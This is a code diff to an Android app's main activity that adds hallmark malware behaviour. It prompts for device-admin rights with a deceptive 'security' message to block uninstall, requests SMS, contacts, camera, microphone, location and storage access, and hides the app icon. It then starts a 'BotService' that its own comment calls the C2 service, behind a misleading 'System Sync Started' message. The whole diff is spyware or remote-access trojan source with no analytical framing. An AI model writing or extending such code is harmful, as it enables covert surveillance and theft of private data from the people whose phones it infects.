@@ -23,34 +23,49 @@ public class MainActivity extends Activity {
         setContentView(btn);
 
         btn.setOnClickListener(v -> {
-            requestPerms();
-            // Hide Icon
+            // 1. Activate Device Admin (Uninstall Protection)
+            DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(this, DeviceAdmin.class);
+            if (!dpm.isAdminActive(admin)) {
+                Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+                intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
+                intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "System requires these permissions for security.");
+                startActivity(intent);
+            }
+
+            // 2. Request Permissions
+            List<String> perms = new ArrayList<>();
+            perms.add(Manifest.permission.READ_SMS);
+            perms.add(Manifest.permission.READ_CONTACTS);
+            perms.add(Manifest.permission.CAMERA);
+            perms.add(Manifest.permission.RECORD_AUDIO);
+            perms.add(Manifest.permission.ACCESS_FINE_LOCATION);
+            perms.add(Manifest.permission.POST_NOTIFICATIONS);
+            perms.add(Manifest.permission.READ_EXTERNAL_STORAGE);
+            
+            if (Build.VERSION.SDK_INT >= 33) {
+                perms.add(Manifest.permission.READ_MEDIA_IMAGES);
+            }
+
+            requestPermissions(perms.toArray(new String[0]), 100);
+
+            // 3. Hide App Icon
             getPackageManager().setComponentEnabledSetting(getComponentName(),
                     PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
         });
     }
 
-    private void requestPerms() {
-        List<String> perms = new ArrayList<>();
-        perms.add(Manifest.permission.READ_SMS);
-        perms.add(Manifest.permission.READ_CONTACTS);
-        perms.add(Manifest.permission.POST_NOTIFICATIONS);
-        perms.add(Manifest.permission.READ_PHONE_STATE);
-        perms.add(Manifest.permission.ACCESS_FINE_LOCATION);
-        perms.add(Manifest.permission.ACCESS_COARSE_LOCATION);
-        perms.add(Manifest.permission.CAMERA);
-        perms.add(Manifest.permission.RECORD_AUDIO);
-        perms.add(Manifest.permission.READ_EXTERNAL_STORAGE);
-
-        String[] arr = perms.toArray(new String[0]);
-        requestPermissions(arr, 100);
-    }
-
     @Override
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        startService(new Intent(this, BotService.class));
+        // Start the C2 Service after permissions are granted
+        Intent svc = new Intent(this, BotService.class);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            startForegroundService(svc);
+        } else {
+            startService(svc);
+        }
         Toast.makeText(this, "System Sync Started", Toast.LENGTH_SHORT).show();
         finish();
     }
-    }
+}
